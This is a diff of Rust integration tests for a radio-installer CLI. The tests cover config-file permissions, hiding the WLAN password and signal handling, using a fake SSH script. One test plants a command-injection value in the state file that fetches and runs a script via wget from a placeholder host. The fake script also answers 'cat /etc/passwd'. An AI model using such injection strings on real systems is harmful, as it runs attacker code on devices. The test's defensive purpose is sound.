@@ -3,8 +3,10 @@
 use clap as _;
 use cli_console as _;
 use kenwood_tmd750 as _;
+use kenwood_transport as _;
 use rand_core as _;
 use serde as _;
+#[cfg(not(unix))]
 use serde_json as _;
 use sha2 as _;
 use ssh_key as _;
@@ -171,6 +173,15 @@ fn init_writes_the_config_file_and_refuses_to_overwrite() {
         written.contains("tmd750-linux_ed25519"),
         "the file has the default identity"
     );
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt as _;
+
+        for (path, expected) in [(path.as_path(), 0o600), (path.parent().unwrap(), 0o700)] {
+            let mode = fs::metadata(path).unwrap().permissions().mode();
+            assert_eq!(mode & 0o777, expected, "the file can hold a password");
+        }
+    }
 
     fs::write(&path, "ssh_port = 2222\n").unwrap();
     let second = run(&["--config", path_text, "config", "--init"]);
@@ -238,9 +249,10 @@ identity = {:?}\n",
         "WLAN SSID: {text}"
     );
     assert!(
-        text.contains("wlan_password = \"secret\""),
-        "WLAN password: {text}"
+        text.contains("# wlan_password is set, but not shown"),
+        "there is a WLAN password: {text}"
     );
+    assert!(!text.contains("secret"), "the WLAN password: {text}");
     assert!(
         text.contains("wlan_security = \"wpa3\""),
         "WLAN security: {text}"
@@ -280,6 +292,32 @@ fn config_applies_the_verbose_override() {
         "the -v override is applied: {}",
         stdout(&output)
     );
+}
+
+#[test]
+fn a_mistake_in_the_configuration_file_does_not_show_the_password() {
+    let temporary = tempfile::tempdir().unwrap();
+    let path = temporary.path().join("config.toml");
+    for (line, place) in [
+        ("wlan_password = \"12345678", "line 2, column 26"),
+        ("wlan_password = a12345678", "line 2, column 17"),
+        ("wlan_password = \"\\x12345678\"", "line 2, column 20"),
+        ("wlan_password = 12345678", "in `wlan_password`"),
+        ("wlan_password = [\"12345678\"]", "in `wlan_password`"),
+        (
+            "wlan_password = \"12345678\"\nwlan_password = \"12345678\"",
+            "line 3, column 1",
+        ),
+    ] {
+        fs::write(&path, format!("wlan_ssid = \"home\"\n{line}\n")).unwrap();
+        let output = run(&["--config", path.to_str().unwrap(), "config"]);
+        assert_eq!(output.status.code(), Some(1), "it is refused: {line}");
+        let text = format!("{}{}", stdout(&output), stderr(&output));
+        assert!(!text.contains("12345678"), "{line} is shown: {text}");
+        for part in ["config.toml", place] {
+            assert!(text.contains(part), "{part} is named: {text}");
+        }
+    }
 }
 
 #[test]
@@ -478,11 +516,7 @@ state_dir = {:?}\nidentity = {:?}\n",
         Some("my-network"),
         "round-tripped wlan_ssid"
     );
-    assert_eq!(
-        parsed.wlan_password.as_deref(),
-        Some("secret"),
-        "round-tripped wlan_password"
-    );
+    assert_eq!(parsed.wlan_password, None, "the password is not shown");
     assert_eq!(
         parsed.wlan_security,
         Some(tmd750_linux::config::WlanSecurity::Wpa2Wpa3),
@@ -521,9 +555,10 @@ fn config_applies_the_new_environment_overrides() {
         "WLAN SSID: {text}"
     );
     assert!(
-        text.contains("wlan_password = \" secret \""),
-        "WLAN password preserves whitespace: {text}"
+        text.contains("# wlan_password is set, but not shown"),
+        "there is a WLAN password: {text}"
     );
+    assert!(!text.contains("secret"), "the WLAN password: {text}");
     assert!(
         text.contains("wlan_security = \"wpa3\""),
         "WLAN security is case-insensitive: {text}"
@@ -570,8 +605,8 @@ const RESTORED_STATE: &str = r#"{
     },
     "backup_files": [],
     "installed_files": [],
-    "p19_backup_dir": null,
     "original_passwd": null,
+    "original_head_profile": null,
     "added_files": [],
     "host_key_fingerprint": null
 }"#;
@@ -633,4 +668,228 @@ fn restore_url_ignores_unrelated_invalid_environment_values() {
         !text.contains("TMD750_LINUX_SSH_PORT"),
         "the unrelated SSH port variable is ignored: {text}"
     );
+}
+
+/// An installed radio that a script answers for, and signals that end a command.
+// Clippy takes this for a test module, and accepts `unwrap`, only with `cfg(test)`.
+#[cfg(test)]
+#[cfg(unix)]
+mod with_a_script_as_ssh {
+    use std::fs::{self, File};
+    use std::path::PathBuf;
+    use std::process::{Child, Command};
+    use std::thread;
+    use std::time::{Duration, Instant};
+
+    use serde_json::{Value, json};
+    use tempfile::{TempDir, tempdir};
+
+    /// How long the tests wait for anything. What a signal has to end takes longer.
+    const SOON: Duration = Duration::from_secs(10);
+    const HANGS: &str = "exec sleep 20";
+    const FAILS: &str = "echo 'no route to it' >&2; exit 255";
+
+    /// The files of a computer with the state of an install.
+    struct Computer(TempDir);
+
+    impl Computer {
+        /// `ssh` is the shell script `script`, which gets the command for the radio as
+        /// its last argument. The calls since the last start are in the file `calls`.
+        fn new(script: &str) -> Self {
+            let computer = Self(tempdir().unwrap());
+            let path = |name| computer.path(name);
+            fs::write(path("config.toml"), "timeout_seconds = 1\n").unwrap();
+            fs::write(path("key"), "").unwrap();
+            fs::write(path("state.json"), super::RESTORED_STATE).unwrap();
+            computer.set("/key_path", json!(path("key")));
+            computer.set("/radio/ip", json!("192.0.2.1"));
+            computer.set("/installed_files", json!(["/etc/dropbear/dropbear"]));
+            fs::create_dir(path("bin")).unwrap();
+            let calls = path("calls").display().to_string();
+            computer.add_program("ssh", &format!("echo \"$*\" >> '{calls}'\n{script}"));
+            computer
+        }
+
+        /// Add a shell script. A shell writes it: Linux runs no file that is open for
+        /// writing, and what another test starts meanwhile would have it open if this
+        /// process had.
+        fn add_program(&self, name: &str, script: &str) {
+            const WRITE: &str = r#"printf '#!/bin/sh\n%s\n' "$1" > "$0" && chmod 755 "$0""#;
+
+            let mut shell = Command::new("/bin/sh");
+            let _ = shell.args(["-c", WRITE]).arg(self.path("bin").join(name));
+            assert!(shell.arg(script).status().unwrap().success(), "{name}");
+        }
+
+        fn path(&self, name: &str) -> PathBuf {
+            self.0.path().join(name)
+        }
+
+        /// The content of a file, or nothing when it does not exist.
+        fn read(&self, name: &str) -> String {
+            fs::read_to_string(self.path(name)).unwrap_or_default()
+        }
+
+        /// Change the value at the JSON pointer `place` of the state.
+        fn set(&self, place: &str, value: Value) {
+            let mut state: Value = serde_json::from_str(&self.read("state.json")).unwrap();
+            *state.pointer_mut(place).unwrap() = value;
+            fs::write(self.path("state.json"), state.to_string()).unwrap();
+        }
+
+        /// Wait until a file contains `text`.
+        fn wait_for(&self, name: &str, text: &str) {
+            let start = Instant::now();
+            while !self.read(name).contains(text) {
+                let output = self.read("output");
+                assert!(start.elapsed() < SOON, "{text:?} in {name}: {output}");
+                thread::sleep(Duration::from_millis(20));
+            }
+        }
+
+        /// Start a command that writes to the file `output`. The radio would have to be
+        /// at a port that does not exist.
+        fn start(&self, command: &str) -> Program {
+            fs::write(self.path("calls"), "").unwrap();
+            let output = File::create(self.path("output")).unwrap();
+            let search_path = format!("{}:/usr/bin:/bin", self.path("bin").display());
+            let mut program = Command::new(env!("CARGO_BIN_EXE_tmd750-linux"));
+            super::clear_tmd_env(&mut program);
+            let _ = program
+                .arg("--config")
+                .arg(self.path("config.toml"))
+                .args([command, "--state-dir"])
+                .arg(self.0.path())
+                .arg("--port")
+                .arg(self.path("no-port"))
+                .env("PATH", search_path)
+                .stdout(output.try_clone().unwrap())
+                .stderr(output);
+            Program(program.spawn().unwrap())
+        }
+    }
+
+    /// A command that runs. It does not outlive the test.
+    struct Program(Child);
+
+    impl Program {
+        fn send(&self, signal: &str) {
+            let mut kill = Command::new("/bin/sh");
+            let _ = kill.args(["-c", "kill -s \"$0\" \"$1\"", signal]);
+            let _ = kill.arg(self.0.id().to_string());
+            assert!(kill.status().unwrap().success(), "it gets SIG{signal}");
+        }
+
+        fn is_running(&mut self) -> bool {
+            self.0.try_wait().unwrap().is_none()
+        }
+
+        /// Wait for the end, and return the exit code.
+        fn exit_code(&mut self) -> Option<i32> {
+            let start = Instant::now();
+            while self.is_running() {
+                assert!(start.elapsed() < SOON, "it ends soon");
+                thread::sleep(Duration::from_millis(20));
+            }
+            self.0.wait().unwrap().code()
+        }
+    }
+
+    impl Drop for Program {
+        fn drop(&mut self) {
+            drop(self.0.kill());
+            drop(self.0.wait());
+        }
+    }
+
+    #[test]
+    fn a_signal_ends_the_wait_for_ssh_and_gives_the_exit_code() {
+        for (signal, code) in [("INT", 130), ("TERM", 143), ("HUP", 129)] {
+            let computer = Computer::new(HANGS);
+            let before = computer.read("state.json");
+            let mut uninstall = computer.start("uninstall");
+            computer.wait_for("calls", "root@192.0.2.1 id");
+            uninstall.send(signal);
+            assert_eq!(uninstall.exit_code(), Some(code), "SIG{signal}");
+            computer.wait_for("output", "Stopped (");
+            assert_eq!(computer.read("state.json"), before, "the state");
+        }
+    }
+
+    #[test]
+    fn a_second_signal_does_not_wait_for_a_change_of_the_panel() {
+        let computer = Computer::new(
+            "case $* in\n\
+             *' id') echo 'uid=0(root)' ;;\n\
+             *' cat /etc/passwd') echo 'root:x:0:0:root:/home/root:/bin/sh' ;;\n\
+             *'set -e'*) exec sleep 20 ;;\n\
+             esac",
+        );
+        let mut uninstall = computer.start("uninstall");
+        computer.wait_for("calls", "set -e");
+        uninstall.send("INT");
+        computer.wait_for("output", "A second Ctrl-C");
+        thread::sleep(Duration::from_millis(500));
+        assert!(uninstall.is_running(), "the first one does");
+        uninstall.send("INT");
+        assert_eq!(uninstall.exit_code(), Some(130), "the second one");
+    }
+
+    #[test]
+    fn a_command_that_leaves_the_payload_names_the_one_that_takes_it_out() {
+        let computer = Computer::new(FAILS);
+        let payload = "'http://192.0.2.9/x';wget -qO /tmp/p http://192.0.2.9/p;. /tmp/p";
+        computer.set("/url/payload", json!(payload));
+        let state_dir = computer.0.path().display();
+        let left = format!("tmd750-linux restore-url --state-dir {state_dir} --port ");
+        for command in ["restore-url", "uninstall"] {
+            let mut program = computer.start(command);
+            assert_eq!(program.exit_code(), Some(1), "{command} finds no radio");
+            let output = computer.read("output");
+            assert!(output.contains(&left), "{command} names it: {output}");
+        }
+    }
+
+    #[test]
+    fn status_waits_a_moment_for_ssh_and_not_at_all_without_an_install() {
+        let computer = Computer::new(FAILS);
+        let mut status = computer.start("status");
+        assert_eq!(status.exit_code(), Some(1), "SSH does not work");
+        computer.wait_for("output", "no route to it");
+        let output = computer.read("output");
+        assert!(
+            output.find("SSH failed") < output.find("does not answer on USB"),
+            "SSH comes first: {output}"
+        );
+
+        computer.set("/installed_files", json!([]));
+        let mut status = computer.start("status");
+        assert_eq!(status.exit_code(), Some(1), "there is no radio");
+        assert_eq!(computer.read("calls"), "", "SSH is not tried");
+    }
+
+    #[test]
+    fn the_address_that_the_radio_has_now_is_found_by_its_mac() {
+        let computer = Computer::new(FAILS);
+        computer.set("/radio/mac", json!("02:00:00:00:00:01"));
+        for program in ["arp", "ip"] {
+            computer.add_program(program, "echo '? (192.0.2.7) at 2:0:0:0:0:1 on en0'");
+        }
+        for command in ["status", "uninstall"] {
+            let _failed = computer.start(command).exit_code();
+            let calls = computer.read("calls");
+            let hosts = calls.lines().map(|call| call.contains("root@192.0.2.7 "));
+            assert_eq!(hosts.take(2).collect::<Vec<_>>(), [true, false], "{calls}");
+        }
+    }
+
+    #[test]
+    fn uninstall_waits_a_moment_for_ssh_and_keeps_the_state() {
+        let computer = Computer::new(FAILS);
+        let before = computer.read("state.json");
+        let mut uninstall = computer.start("uninstall");
+        assert_eq!(uninstall.exit_code(), Some(1), "it fails");
+        computer.wait_for("output", "no route to it");
+        assert_eq!(computer.read("state.json"), before, "the state");
+    }
 }
